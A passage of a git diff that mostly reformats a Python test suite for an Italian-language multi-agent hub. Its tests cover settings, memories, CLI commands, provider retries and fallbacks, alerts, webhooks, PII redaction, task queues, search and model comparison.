@@ -3902,8 +4381,7 @@ class TestServer(ServerCase):
         self.assertTrue(panel["paused"])
         self.call("POST", "/api/settings", {"key": "pausa", "value": False})
 
-        _, answer = self.call("POST", "/api/settings",
-                              {"key": "tetto_giorno", "value": 5})
+        _, answer = self.call("POST", "/api/settings", {"key": "tetto_giorno", "value": 5})
         self.assertEqual(answer["value"], 5.0)
         self.call("POST", "/api/settings", {"key": "tetto_giorno", "value": 0})
 
@@ -3923,23 +4401,23 @@ class TestServer(ServerCase):
         _, created = self.call("POST", "/api/agents", {"name": "Memoria"})
         agent_id = created["agent"]["id"]
 
-        status, added = self.call("POST", "/api/memories",
-                                  {"agent": agent_id, "text": "si consegna il venerdi"})
+        status, added = self.call(
+            "POST", "/api/memories", {"agent": agent_id, "text": "si consegna il venerdi"}
+        )
         self.assertEqual(status, 200)
         self.assertEqual(added["memory"]["kind"], "appunto")
 
         _, listed = self.call("GET", "/api/memories?agent=" + agent_id)
-        self.assertEqual([m["text"] for m in listed["memories"]],
-                         ["si consegna il venerdi"])
+        self.assertEqual([m["text"] for m in listed["memories"]], ["si consegna il venerdi"])
 
-        _, gone = self.call("POST", "/api/memories/forget",
-                            {"agent": agent_id, "text": "venerdi"})
+        _, gone = self.call("POST", "/api/memories/forget", {"agent": agent_id, "text": "venerdi"})
         self.assertEqual(gone["forgotten"], 1)
 
     def test_an_empty_memory_is_refused_and_a_ghost_agent_too(self):
         _, created = self.call("POST", "/api/agents", {"name": "Vuoto"})
-        status, _ = self.call("POST", "/api/memories",
-                              {"agent": created["agent"]["id"], "text": "  "})
+        status, _ = self.call(
+            "POST", "/api/memories", {"agent": created["agent"]["id"], "text": "  "}
+        )
         self.assertEqual(status, 400)
         status, _ = self.call("GET", "/api/memories?agent=ffffffffffff")
         self.assertEqual(status, 404)
@@ -3948,8 +4426,7 @@ class TestServer(ServerCase):
         _, one = self.call("POST", "/api/agents", {"name": "Uno"})
         _, two = self.call("POST", "/api/agents", {"name": "Due"})
         members = [two["agent"]["id"], one["agent"]["id"]]
-        _, room = self.call("POST", "/api/rooms",
-                            {"name": "Sala HTTP", "members": members})
+        _, room = self.call("POST", "/api/rooms", {"name": "Sala HTTP", "members": members})
         self.assertEqual(room["room"]["members"], members)
 
     def test_clearing_a_thread_empties_it(self):
@@ -3965,14 +4442,23 @@ class TestCli(ServerCase):
 
     def cli(self, *argv) -> tuple[int, str]:
         from agenthub import cli
+
         out = io.StringIO()
         with contextlib.redirect_stdout(out):
-            code = cli.main(["--url", f"http://127.0.0.1:{self.port}",
-                             "--token", self.server_module.TOKEN, *argv])
+            code = cli.main(
+                [
+                    "--url",
+                    f"http://127.0.0.1:{self.port}",
+                    "--token",
+                    self.server_module.TOKEN,
+                    *argv,
+                ]
+            )
         return code, out.getvalue()
 
     def test_a_number_on_the_command_line_stays_a_number(self):
         from agenthub import cli
+
         self.assertEqual(cli._typed("8000"), 8000)
         self.assertEqual(cli._typed("0.5"), 0.5)
         self.assertIs(cli._typed("si"), True)
@@ -3980,14 +4466,21 @@ class TestCli(ServerCase):
         self.assertEqual(cli._typed("python script.py"), "python script.py")
 
     def test_an_agent_can_be_created_and_then_changed(self):
-        code, out = self.cli("add", "--name", "DaRiga", "--kind", "terminal",
-                             "--param", "command=echo ciao",
-                             "--param", "timeoutSeconds=30")
+        code, out = self.cli(
+            "add",
+            "--name",
+            "DaRiga",
+            "--kind",
+            "terminal",
+            "--param",
+            "command=echo ciao",
+            "--param",
+            "timeoutSeconds=30",
+        )
         self.assertEqual(code, 0)
         self.assertIn("pronto", out)
 
-        code, out = self.cli("set", "DaRiga", "--role", "ripete",
-                             "--param", "contextBudget=8000")
+        code, out = self.cli("set", "DaRiga", "--role", "ripete", "--param", "contextBudget=8000")
         self.assertEqual(code, 0)
 
         _, body = self.call("GET", "/api/agents")
@@ -3995,12 +4488,14 @@ class TestCli(ServerCase):
         self.assertEqual(agent["role"], "ripete")
         self.assertEqual(agent["params"]["contextBudget"], 8000)
         self.assertEqual(agent["params"]["timeoutSeconds"], 30)
-        self.assertEqual(agent["params"]["command"], "echo ciao",
-                         "changing one parameter must not lose the others")
+        self.assertEqual(
+            agent["params"]["command"],
+            "echo ciao",
+            "changing one parameter must not lose the others",
+        )
 
     def test_disabling_an_agent_from_the_command_line(self):
-        self.cli("add", "--name", "DaSpegnere", "--kind", "terminal",
-                 "--param", "command=echo x")
+        self.cli("add", "--name", "DaSpegnere", "--kind", "terminal", "--param", "command=echo x")
         code, _ = self.cli("set", "DaSpegnere", "--enabled", "no")
         self.assertEqual(code, 0)
         _, body = self.call("GET", "/api/agents")
@@ -4014,8 +4509,9 @@ class TestCli(ServerCase):
 
     def test_a_connector_is_configured_listed_probed_and_removed(self):
         command = _server_command(LEGACY_SERVER)
-        code, out = self.cli("server-add", "--name", "prova",
-                             "--command", command, "--env", "TOKEN=abc")
+        code, out = self.cli(
+            "server-add", "--name", "prova", "--command", command, "--env", "TOKEN=abc"
+        )
         self.assertEqual(code, 0, out)
         self.assertIn("configurato", out)
 
@@ -4036,18 +4532,15 @@ class TestCli(ServerCase):
         connectors.shutdown()
 
     def test_a_connector_that_does_not_answer_is_reported_as_such(self):
-        self.cli("server-add", "--name", "rotto",
-                 "--command", "comando-che-non-esiste-42")
+        self.cli("server-add", "--name", "rotto", "--command", "comando-che-non-esiste-42")
         code, out = self.cli("server-tools", "rotto")
         self.assertEqual(code, 1)
         self.assertIn("non risponde", out)
         self.cli("server-remove", "rotto")
 
     def test_the_memory_command_writes_lists_and_forgets(self):
-        self.cli("add", "--name", "Mnemo", "--kind", "terminal",
-                 "--param", "command=echo x")
-        code, out = self.cli("memory", "Mnemo", "--remember",
-                             "il capitolato cambia il lunedi")
+        self.cli("add", "--name", "Mnemo", "--kind", "terminal", "--param", "command=echo x")
+        code, out = self.cli("memory", "Mnemo", "--remember", "il capitolato cambia il lunedi")
         self.assertEqual(code, 0)
         self.assertIn("il capitolato cambia il lunedi", out)
         _, after = self.cli("memory", "Mnemo", "--forget", "capitolato")
@@ -4071,11 +4564,9 @@ class FlakyProvider(FakeProvider):
 
     def __call__(self, agent, secret, system, messages, on_chunk, *rest, **kw):
         if agent["name"] == self.broken:
-            self.calls.append({"agent": agent["name"], "system": system,
-                               "messages": messages})
+            self.calls.append({"agent": agent["name"], "system": system, "messages": messages})
             raise ProviderError("servizio non raggiungibile")
-        return super().__call__(agent, secret, system, messages, on_chunk,
-                                *rest, **kw)
+        return super().__call__(agent, secret, system, messages, on_chunk, *rest, **kw)
 
 
 class RetryProvider(FakeProvider):
@@ -4086,10 +4577,17 @@ class RetryProvider(FakeProvider):
         self.broken = broken
         self.failures = failures
 
-    def __call__(self, agent, secret, system, messages, on_chunk,
-                 cancelled=lambda: False, register=lambda _p: None):
-        self.calls.append({"agent": agent["name"], "system": system,
-                           "messages": messages})
+    def __call__(
+        self,
+        agent,
+        secret,
+        system,
+        messages,
+        on_chunk,
+        cancelled=lambda: False,
+        register=lambda _p: None,
+    ):
+        self.calls.append({"agent": agent["name"], "system": system, "messages": messages})
         if agent["name"] == self.broken and self.failures > 0:
             self.failures -= 1
             raise ProviderError("HTTP 429: troppo traffico", retryable=True)
@@ -4103,11 +4601,10 @@ class TestRiserva(HubCase):
     """Quando un servizio non risponde, il turno passa alla riserva."""
 
     def _pair(self, **primary):
-        backup = self.store.add_agent(name="Vice", kind="api",
-                                      provider="anthropic",
-                                      model="claude-sonnet-5")
-        fields = {"name": "Primo", "kind": "api", "provider": "openai",
-                  "model": "gpt-mai-visto"}
+        backup = self.store.add_agent(
+            name="Vice", kind="api", provider="anthropic", model="claude-sonnet-5"
+        )
+        fields = {"name": "Primo", "kind": "api", "provider": "openai", "model": "gpt-mai-visto"}
         fields.update(primary)
         fields.setdefault("params", {"riserva": "Vice"})
         return self.store.add_agent(**fields), backup
@@ -4157,8 +4654,7 @@ class TestRiserva(HubCase):
         self.assertTrue(self.store.ledger.verify()["ok"])
 
     def test_the_bill_follows_the_model_that_actually_answered(self):
-        self.install(FlakyProvider("Primo",
-                                   usage={"tokensIn": 120_000, "tokensOut": 900}))
+        self.install(FlakyProvider("Primo", usage={"tokensIn": 120_000, "tokensOut": 900}))
         agent, _ = self._pair()
         thread = "agent:" + agent["id"]
         self.hub.say_to_agent(agent["id"], "ciao")
@@ -4174,30 +4670,34 @@ class TestRetry(HubCase):
     """Gli errori transitori si ritentano, prima di cadere sulla riserva."""
 
     def _agent(self, **params):
-        return self.store.add_agent(name="Primo", kind="api", provider="openai",
-                                    model="m", params=params)
+        return self.store.add_agent(
+            name="Primo", kind="api", provider="openai", model="m", params=params
+        )
 
     def _call(self, agent, provider):
         self.install(provider)
         with mock.patch("agenthub.hub.time.sleep", return_value=None):
             return self.hub._provider_call(
-                agent, "system", [{"role": "user", "content": [{"text": "x"}]}],
-                lambda *_: None, lambda: False, lambda _p: None)
+                agent,
+                "system",
+                [{"role": "user", "content": [{"text": "x"}]}],
+                lambda *_: None,
+                lambda: False,
+                lambda _p: None,
+            )
 
     def test_retries_are_two_for_api_and_zero_for_terminal(self):
         self.assertEqual(self.hub._retries_for({"kind": "api", "params": {}}), 2)
         self.assertEqual(self.hub._retries_for({"kind": "terminal", "params": {}}), 0)
-        self.assertEqual(self.hub._retries_for(
-            {"kind": "api", "params": {"retries": 5}}), 5)
-        self.assertEqual(self.hub._retries_for(
-            {"kind": "terminal", "params": {"retries": 1}}), 1)
+        self.assertEqual(self.hub._retries_for({"kind": "api", "params": {"retries": 5}}), 5)
+        self.assertEqual(self.hub._retries_for({"kind": "terminal", "params": {"retries": 1}}), 1)
 
     def test_a_transient_error_is_retried_then_succeeds(self):
         agent = self._agent()
         fake = RetryProvider("Primo", failures=2)
         usage, who = self._call(agent, fake)
         self.assertEqual(who["name"], "Primo")
-        self.assertEqual(len(fake.calls), 3)   # due errori + la risposta
+        self.assertEqual(len(fake.calls), 3)  # due errori + la risposta
 
     def test_a_permanent_error_is_not_retried(self):
         agent = self._agent()
@@ -4215,13 +4715,12 @@ class TestRetry(HubCase):
 
     def test_after_retries_it_falls_back_to_the_backup(self):
         agent = self._agent(riserva="Vice")
-        self.store.add_agent(name="Vice", kind="api", provider="anthropic",
-                             model="claude-sonnet-5")
+        self.store.add_agent(name="Vice", kind="api", provider="anthropic", model="claude-sonnet-5")
         fake = RetryProvider("Primo", failures=99)
         usage, who = self._call(agent, fake)
         self.assertEqual(who["name"], "Vice")
         primari = [c for c in fake.calls if c["agent"] == "Primo"]
-        self.assertEqual(len(primari), 3)     # un colpo + due ritentativi
+        self.assertEqual(len(primari), 3)  # un colpo + due ritentativi
 
 
 class TestCatalog(unittest.TestCase):
@@ -4230,8 +4729,17 @@ class TestCatalog(unittest.TestCase):
     def test_every_entry_has_the_fields_the_page_reads(self):
         entries = catalog.all_entries()
         self.assertGreaterEqual(len(entries), 29)
-        required = ("key", "name", "description", "category", "command",
-                    "env", "argLabel", "danger", "note")
+        required = (
+            "key",
+            "name",
+            "description",
+            "category",
+            "command",
+            "env",
+            "argLabel",
+            "danger",
+            "note",
+        )
         for row in entries:
             for field in required:
                 self.assertIn(field, row, f"{row.get('key')} senza {field}")
@@ -4266,18 +4774,27 @@ class TestNotify(unittest.TestCase):
 
     def test_notify_dispatches_to_pushover_and_email(self):
         seen = []
-        with mock.patch("agenthub.alerts._pushover") as push, \
-             mock.patch("agenthub.alerts._email") as mail:
-            alert = alert_module.notify(seen.append, "prova", "ciao", "attenzione",
-                                        pushover="u1:t1",
-                                        smtp={"host": "h", "to": "a@b.c"})
+        with (
+            mock.patch("agenthub.alerts._pushover") as push,
+            mock.patch("agenthub.alerts._email") as mail,
+        ):
+            alert = alert_module.notify(
+                seen.append,
+                "prova",
+                "ciao",
+                "attenzione",
+                pushover="u1:t1",
+                smtp={"host": "h", "to": "a@b.c"},
+            )
         push.assert_called_once_with("u1:t1", alert)
         mail.assert_called_once_with({"host": "h", "to": "a@b.c"}, alert)
         self.assertEqual(alert["testo"], "ciao")
 
     def test_pushover_posts_the_message(self):
-        with mock.patch("agenthub.alerts.httpx.post") as post, \
-             mock.patch("agenthub.alerts.threading.Thread", _ImmediateThread):
+        with (
+            mock.patch("agenthub.alerts.httpx.post") as post,
+            mock.patch("agenthub.alerts.threading.Thread", _ImmediateThread),
+        ):
             alert_module._pushover("u1:t1", {"tipo": "prova", "testo": "ciao"})
         data = post.call_args.kwargs["data"]
         self.assertEqual(data["user"], "u1")
@@ -4285,11 +4802,21 @@ class TestNotify(unittest.TestCase):
         self.assertEqual(data["message"], "ciao")
 
     def test_email_sends_via_smtp(self):
-        with mock.patch("smtplib.SMTP") as smtp, \
-             mock.patch("agenthub.alerts.threading.Thread", _ImmediateThread):
-            alert_module._email({"host": "h", "port": 587, "to": "a@b.c",
-                                 "from": "x@y.z", "user": "u", "password": "p"},
-                                {"tipo": "prova", "testo": "ciao"})
+        with (
+            mock.patch("smtplib.SMTP") as smtp,
+            mock.patch("agenthub.alerts.threading.Thread", _ImmediateThread),
+        ):
+            alert_module._email(
+                {
+                    "host": "h",
+                    "port": 587,
+                    "to": "a@b.c",
+                    "from": "x@y.z",
+                    "user": "u",
+                    "password": "p",
+                },
+                {"tipo": "prova", "testo": "ciao"},
+            )
         self.assertTrue(smtp.called)
 
 
@@ -4306,15 +4833,20 @@ class TestEvents(unittest.TestCase):
         store = mock.Mock()
         store.event_hooks.return_value = [
             {"event": "missione", "url": "http://a", "secret": ""},
-            {"event": "riserva", "url": "http://b", "secret": "seg"}]
-        with mock.patch("agenthub.events.httpx.post") as post, \
-             mock.patch("agenthub.events.threading.Thread", _ImmediateThread):
+            {"event": "riserva", "url": "http://b", "secret": "seg"},
+        ]
+        with (
+            mock.patch("agenthub.events.httpx.post") as post,
+            mock.patch("agenthub.events.threading.Thread", _ImmediateThread),
+        ):
             events.dispatch(store, "missione", {"id": "m1"})
         self.assertEqual(post.call_count, 1)
         self.assertEqual(post.call_args.args[0], "http://a")
         # nessun gancio per "altro" -> nessuna POST
-        with mock.patch("agenthub.events.httpx.post") as post2, \
-             mock.patch("agenthub.events.threading.Thread", _ImmediateThread):
+        with (
+            mock.patch("agenthub.events.httpx.post") as post2,
+            mock.patch("agenthub.events.threading.Thread", _ImmediateThread),
+        ):
             events.dispatch(store, "altro", {})
         self.assertEqual(post2.call_count, 0)
 
@@ -4323,8 +4855,9 @@ class TestEventsHttp(ServerCase):
     """Le rotte dei ganci webhook, da un browser vero."""
 
     def test_hooks_can_be_added_listed_and_deleted(self):
-        status, body = self.call("POST", "/api/events/hooks",
-                                 {"event": "missione", "url": "http://a"})
+        status, body = self.call(
+            "POST", "/api/events/hooks", {"event": "missione", "url": "http://a"}
+        )
         self.assertEqual(status, 200)
         hook_id = body["hook"]["id"]
 
@@ -4342,12 +4875,14 @@ class TestEventsHttp(ServerCase):
         self.assertEqual(status, 400)
 
     def test_emit_runs_the_bus(self):
-        self.call("POST", "/api/events/hooks",
-                  {"event": "prova", "url": "http://a"})
-        with mock.patch("agenthub.events.httpx.post") as post, \
-             mock.patch("agenthub.events.threading.Thread", _ImmediateThread):
-            status, body = self.call("POST", "/api/events/emit",
-                                     {"event": "prova", "payload": {"k": "v"}})
+        self.call("POST", "/api/events/hooks", {"event": "prova", "url": "http://a"})
+        with (
+            mock.patch("agenthub.events.httpx.post") as post,
+            mock.patch("agenthub.events.threading.Thread", _ImmediateThread),
+        ):
+            status, body = self.call(
+                "POST", "/api/events/emit", {"event": "prova", "payload": {"k": "v"}}
+            )
         self.assertEqual(status, 200)
         self.assertEqual(post.call_count, 1)
 
@@ -4356,8 +4891,10 @@ class TestGuardrails(unittest.TestCase):
     """Redazione dei dati personali e moderazione dei contenuti."""
 
     def test_redact_masks_email_card_iban_and_token(self):
-        text = "scrivi a mario@esempio.it, carta 4111 1111 1111 1111," \
-               " iban IT60X0542811101000000123456, chiave sk-abcdef123456"
+        text = (
+            "scrivi a mario@esempio.it, carta 4111 1111 1111 1111,"
+            " iban IT60X0542811101000000123456, chiave sk-abcdef123456"
+        )
         out = guardrails.redact(text)
         self.assertNotIn("mario@esempio.it", out)
         self.assertNotIn("4111 1111 1111 1111", out)
@@ -4370,8 +4907,7 @@ class TestGuardrails(unittest.TestCase):
         self.assertEqual(guardrails.blocked("tutto a posto"), [])
 
     def test_scrub_returns_both_the_clean_text_and_the_violations(self):
-        clean, violations = guardrails.scrub(
-            "mail a mario@esempio.it e password: topsecret")
+        clean, violations = guardrails.scrub("mail a mario@esempio.it e password: topsecret")
         self.assertNotIn("mario@esempio.it", clean)
         self.assertTrue(violations)
 
@@ -4380,26 +4916,25 @@ class TestGuardrailsHttp(ServerCase):
     """Le rotte dei guardrail, e la redazione sulle risposte."""
 
     def test_redact_route_masks_the_text(self):
-        status, body = self.call("POST", "/api/guardrails/redact",
-                                 {"text": "mail a mario@esempio.it"})
+        status, body = self.call(
+            "POST", "/api/guardrails/redact", {"text": "mail a mario@esempio.it"}
+        )
         self.assertEqual(status, 200)
         self.assertNotIn("mario@esempio.it", body["text"])
 
     def test_check_route_lists_the_violations(self):
-        status, body = self.call("POST", "/api/guardrails/check",
-                                 {"text": "password: pippo"})
+        status, body = self.call("POST", "/api/guardrails/check", {"text": "password: pippo"})
         self.assertEqual(status, 200)
         self.assertTrue(body["violations"])
 
     def test_messages_are_redacted_when_the_knob_is_on(self):
-        agent = self.server_module.STORE.add_agent(name="Dora", kind="api",
-                                                   provider="p", model="m")
+        agent = self.server_module.STORE.add_agent(name="Dora", kind="api", provider="p", model="m")
         self.server_module.STORE.add_message(
-            "agent:" + agent["id"], "agent", "Dora", "scrivi a mario@esempio.it")
+            "agent:" + agent["id"], "agent", "Dora", "scrivi a mario@esempio.it"
+        )
         self.server_module.STORE.set_setting("redazione_pii", True)
         try:
-            status, body = self.call(
-                "GET", "/api/messages?thread=agent:" + agent["id"])
+            status, body = self.call("GET", "/api/messages?thread=agent:" + agent["id"])
         finally:
             self.server_module.STORE.set_setting("redazione_pii", False)
         self.assertEqual(status, 200)
@@ -4413,20 +4948,18 @@ class TestSharing(unittest.TestCase):
         self.store = _temp_store()
 
     def test_an_operator_sees_only_their_own_and_the_shared_ones(self):
-        self.store.add_agent(name="Mio", kind="api", provider="p", model="m",
-                             owner="alice")
-        self.store.add_agent(name="Condiviso", kind="api", provider="p",
-                             model="m", owner="bob", shared=True)
-        self.store.add_agent(name="Altrui", kind="api", provider="p", model="m",
-                             owner="bob")
+        self.store.add_agent(name="Mio", kind="api", provider="p", model="m", owner="alice")
+        self.store.add_agent(
+            name="Condiviso", kind="api", provider="p", model="m", owner="bob", shared=True
+        )
+        self.store.add_agent(name="Altrui", kind="api", provider="p", model="m", owner="bob")
         names = {a["name"] for a in self.store.agents(owner="alice")}
         self.assertIn("Mio", names)
         self.assertIn("Condiviso", names)
         self.assertNotIn("Altrui", names)
 
     def test_shared_can_be_toggled(self):
-        agent = self.store.add_agent(name="Mio", kind="api", provider="p",
-                                     model="m", owner="alice")
+        agent = self.store.add_agent(name="Mio", kind="api", provider="p", model="m", owner="alice")
         self.assertFalse(agent["shared"])
         updated = self.store.update_agent(agent["id"], shared=True)
         self.assertTrue(updated["shared"])
@@ -4440,15 +4973,16 @@ class TestEmbeddings(unittest.TestCase):
         with mock.patch("agenthub.embeddings.httpx.post") as post:
             post.return_value = mock.Mock(
                 raise_for_status=lambda: None,
-                json=lambda: {"data": [{"embedding": [0.1, 0.2, 0.3]}]})
+                json=lambda: {"data": [{"embedding": [0.1, 0.2, 0.3]}]},
+            )
             self.assertEqual(fn("ciao"), [0.1, 0.2, 0.3])
 
     def test_ollama_embedder_returns_the_vector(self):
         fn = embeddings_module.ollama_embedder()
         with mock.patch("agenthub.embeddings.httpx.post") as post:
             post.return_value = mock.Mock(
-                raise_for_status=lambda: None,
-                json=lambda: {"embeddings": [[0.4, 0.5]]})
+                raise_for_status=lambda: None, json=lambda: {"embeddings": [[0.4, 0.5]]}
+            )
             self.assertEqual(fn("ciao"), [0.4, 0.5])
 
     def test_configure_with_empty_provider_stays_local(self):
@@ -4463,14 +4997,17 @@ class TestEmbeddings(unittest.TestCase):
     def test_configure_ollama_uses_the_local_service(self):
         store = mock.Mock()
         store.setting.side_effect = lambda key: {
-            "embedding_provider": "ollama", "embedding_model": "m",
-            "embedding_base": "http://localhost:11434", "embedding_key": ""}.get(key)
+            "embedding_provider": "ollama",
+            "embedding_model": "m",
+            "embedding_base": "http://localhost:11434",
+            "embedding_key": "",
+        }.get(key)
         embeddings_module.configure(store)
         try:
             with mock.patch("agenthub.embeddings.httpx.post") as post:
                 post.return_value = mock.Mock(
-                    raise_for_status=lambda: None,
-                    json=lambda: {"embeddings": [[0.7, 0.8]]})
+                    raise_for_status=lambda: None, json=lambda: {"embeddings": [[0.7, 0.8]]}
+                )
                 self.assertEqual(embeddings_module.embed("x"), [0.7, 0.8])
         finally:
             embeddings_module.set_embedder(None)
@@ -4489,6 +5026,7 @@ class TestProvidersMore(unittest.TestCase):
 
 
 # --------------------------------------------------------- coda di compiti
+
 
 class TestTaskQueue(unittest.TestCase):
     """La coda: quello che resta da fare, e chi lo ha mosso."""
@@ -4538,13 +5076,14 @@ class TestTaskProtocol(unittest.TestCase):
         self.agent = self.store.add_agent(name="Capo")
 
     def test_a_malformed_line_is_skipped_not_fatal(self):
-        found = task_queue.parse("```compito\n{non json}\n{\"nuovo\": \"vero\"}\n```")
+        found = task_queue.parse('```compito\n{non json}\n{"nuovo": "vero"}\n```')
         self.assertEqual(found, [{"nuovo": "vero"}])
 
     def test_no_more_than_the_ceiling_is_taken(self):
         lines = "\n".join('{"nuovo": "c%d"}' % n for n in range(30))
-        self.assertEqual(len(task_queue.parse("```compito\n" + lines + "\n```")),
-                         task_queue.MAX_OPS)
+        self.assertEqual(
+            len(task_queue.parse("```compito\n" + lines + "\n```")), task_queue.MAX_OPS
+        )
 
     def test_opening_a_task_records_who_opened_it(self):
         task_queue.apply(self.store, self.agent, [{"nuovo": "montare il ponteggio"}])
@@ -4555,22 +5094,23 @@ class TestTaskProtocol(unittest.TestCase):
 
     def test_a_task_is_named_by_title_as_well_as_by_id(self):
         self.store.add_task("posare i cavi")
-        lines = task_queue.apply(self.store, self.agent,
-                                 [{"fatta": "posare i cavi"}])
+        lines = task_queue.apply(self.store, self.agent, [{"fatta": "posare i cavi"}])
         self.assertEqual(self.store.tasks()[0]["state"], "fatta")
         self.assertIn("[compito fatta]", lines[0])
 
     def test_taking_a_task_in_hand_puts_a_name_on_it(self):
         self.store.add_task("intonacare")
-        task_queue.apply(self.store, self.agent,
-                         [{"stato": "intonacare", "a": "in corso"}])
+        task_queue.apply(self.store, self.agent, [{"stato": "intonacare", "a": "in corso"}])
         task = self.store.tasks()[0]
         self.assertEqual((task["state"], task["ownerName"]), ("in corso", "Capo"))
 
     def test_blocking_a_task_writes_down_why(self):
         self.store.add_task("gettare il solaio")
-        task_queue.apply(self.store, self.agent,
-                         [{"bloccata": "gettare il solaio", "perche": "manca il cemento"}])
+        task_queue.apply(
+            self.store,
+            self.agent,
+            [{"bloccata": "gettare il solaio", "perche": "manca il cemento"}],
+        )
         task = self.store.tasks()[0]
         self.assertEqual(task["state"], "bloccata")
         self.assertIn("manca il cemento", task["detail"])
@@ -4585,8 +5125,10 @@ class TestTaskQueueLive(HubCase):
     """Chi guarda la pagina deve vedere il movimento nello stesso istante."""
 
     def test_an_agent_moves_the_queue_from_inside_its_reply(self):
-        reply = ('Comincio.\n\n```compito\n'
-                 '{"nuovo": "scrivere il rapporto", "dettaglio": "due pagine"}\n```')
+        reply = (
+            "Comincio.\n\n```compito\n"
+            '{"nuovo": "scrivere il rapporto", "dettaglio": "due pagine"}\n```'
+        )
         self.install(FakeProvider(reply=lambda agent, messages: reply))
         agent = self.store.add_agent(name="Dora")
         thread = "agent:" + agent["id"]
@@ -4596,8 +5138,7 @@ class TestTaskQueueLive(HubCase):
         task = self.store.tasks()[0]
         self.assertEqual(task["title"], "scrivere il rapporto")
         self.assertEqual(task["author"], "Dora")
-        self.assertTrue(_wait_for(
-            lambda: any(e["kind"] == "tasks" for e in self.events)))
+        self.assertTrue(_wait_for(lambda: any(e["kind"] == "tasks" for e in self.events)))
 
     def test_an_agent_with_the_power_off_leaves_the_queue_alone(self):
         reply = '```compito\n{"nuovo": "non deve comparire"}\n```'
@@ -4644,6 +5185,7 @@ class TestTaskApi(ServerCase):
 
 # --------------------------------------------------- ricerca e avvisi
 
+
 class TestSearch(unittest.TestCase):
     """Ritrovare una frase detta settimane fa, senza scorrere."""
 
@@ -4665,8 +5207,7 @@ class TestSearch(unittest.TestCase):
 
     def test_the_search_can_be_kept_to_one_thread(self):
         self.assertEqual(len(self.store.search_messages("preventivo")), 1)
-        self.assertEqual(
-            self.store.search_messages("preventivo", thread="agent:aaa"), [])
+        self.assertEqual(self.store.search_messages("preventivo", thread="agent:aaa"), [])
 
     def test_the_newest_comes_first(self):
         found = self.store.search_messages("chiave")
@@ -4688,6 +5229,7 @@ class TestAlerts(unittest.TestCase):
     def test_a_broken_page_does_not_break_the_alert(self):
         def rotto(_event):
             raise RuntimeError("la pagina non c'e' piu'")
+
         alert_module.notify(rotto, "spesa", "vicino al tetto", "attenzione")
         self.assertEqual(len(alert_module.recent()), 1)
 
@@ -4713,9 +5255,8 @@ class TestAlerts(unittest.TestCase):
 
 
 class TestSearchApi(ServerCase):
-
     def test_the_search_answers_over_http(self):
-        status, body = self.call("GET", "/api/search?q=" )
+        status, body = self.call("GET", "/api/search?q=")
         self.assertEqual(status, 200)
         self.assertEqual(body["results"], [])
 
@@ -4731,14 +5272,17 @@ class TestSearchApi(ServerCase):
 
 # ------------------------------------------------------ confronto affiancato
 
+
 class TestComparison(HubCase):
     """La stessa domanda a piu' modelli, e la scelta che ne resta."""
 
     def _two(self):
-        uno = self.store.add_agent(name="Uno", kind="api", provider="deepseek",
-                                   model="deepseek-chat")
-        due = self.store.add_agent(name="Due", kind="api", provider="anthropic",
-                                   model="claude-sonnet-5")
+        uno = self.store.add_agent(
+            name="Uno", kind="api", provider="deepseek", model="deepseek-chat"
+        )
+        due = self.store.add_agent(
+            name="Due", kind="api", provider="anthropic", model="claude-sonnet-5"
+        )
         return uno, due
 
     def test_one_agent_alone_is_not_a_comparison(self):
@@ -4754,18 +5298,19 @@ class TestComparison(HubCase):
         uno, due = self._two()
         out = self.hub.compare("come si fa?", [uno["id"], due["id"]])
         thread = out["thread"]
-        self.assertTrue(_wait_for(lambda: len(
-            [m for m in self.store.messages(thread) if m["role"] == "agent"]) == 2))
-        authors = sorted(m["author"] for m in self.store.messages(thread)
-                         if m["role"] == "agent")
+        self.assertTrue(
+            _wait_for(
+                lambda: len([m for m in self.store.messages(thread) if m["role"] == "agent"]) == 2
+            )
+        )
+        authors = sorted(m["author"] for m in self.store.messages(thread) if m["role"] == "agent")
         self.assertEqual(authors, ["Due", "Uno"])
 
     def test_the_choice_is_recorded_with_the_name_of_the_winner(self):
         self.install(FakeProvider())
         uno, due = self._two()
         out = self.hub.compare("come si fa?", [uno["id"], due["id"]])
-        decided = self.store.decide_comparison(out["comparisonId"], due["id"],
-                                               "piu' preciso")
+        decided = self.store.decide_comparison(out["comparisonId"], due["id"], "piu' preciso")
         self.assertEqual(decided["winnerName"], "Due")
         self.assertEqual(decided["why"], "piu' preciso")
 
@@ -4774,11 +5319,17 @@ class TestComparison(HubCase):
         uno, due = self._two()
         out = self.hub.compare("come si fa?", [uno["id"], due["id"]])
         thread = out["thread"]
-        self.assertTrue(_wait_for(lambda: len(
-            [m for m in self.store.messages(thread) if m["role"] == "agent"]) == 2))
+        self.assertTrue(
+            _wait_for(
+                lambda: len([m for m in self.store.messages(thread) if m["role"] == "agent"]) == 2
+            )
+        )
         self.store.decide_comparison(out["comparisonId"], due["id"])
-        pairs = [row for row in datasets.preferences(self.store)
-                 if row["meta"].get("fonte") == "confronti"]
+        pairs = [
+            row
+            for row in datasets.preferences(self.store)
+            if row["meta"].get("fonte") == "confronti"
+        ]
         self.assertEqual(len(pairs), 1)
         self.assertIn("[Due]", pairs[0]["scelto"])
         self.assertIn("[Uno]", pairs[0]["scartato"])
@@ -4787,10 +5338,22 @@ class TestComparison(HubCase):
         self.install(FakeProvider())
         uno, due = self._two()
         out = self.hub.compare("come si fa?", [uno["id"], due["id"]])
-        self.assertTrue(_wait_for(lambda: len(
-            [m for m in self.store.messages(out["thread"]) if m["role"] == "agent"]) == 2))
-        self.assertEqual([row for row in datasets.preferences(self.store)
-                          if row["meta"].get("fonte") == "confronti"], [])
+        self.assertTrue(
+            _wait_for(
+                lambda: (
+                    len([m for m in self.store.messages(out["thread"]) if m["role"] == "agent"])
+                    == 2
+                )
+            )
+        )
+        self.assertEqual(
+            [
+                row
+                for row in datasets.preferences(self.store)
+                if row["meta"].get("fonte") == "confronti"
+            ],
+            [],
+        )
 
 
 # ------------------------------------------------------------- arena
@@ -4801,12 +5364,10 @@ class TestArena(unittest.TestCase):
         self.store = _temp_store()
 
     def _agent(self, name):
-        return self.store.add_agent(name=name, kind="api", provider="p",
-                                    model=name)
+        return self.store.add_agent(name=name, kind="api", provider="p", model=name)
 
     def test_expected_is_symmetric(self):
-        self.assertAlmostEqual(arena.expected(1600, 1400)
-                               + arena.expected(1400, 1600), 1.0)
+        self.assertAlmostEqual(arena.expected(1600, 1400) + arena.expected(1400, 1600), 1.0)
 
     def test_a_win_moves_points_without_creating_them(self):
         a, b = arena.duel(1500, 1500, True)
@@ -4823,8 +5384,7 @@ class TestArena(unittest.TestCase):
     def test_deciding_a_comparison_updates_the_rating(self):
         uno = self._agent("Uno")
         due = self._agent("Due")
-        comparison = self.store.add_comparison("come si fa?",
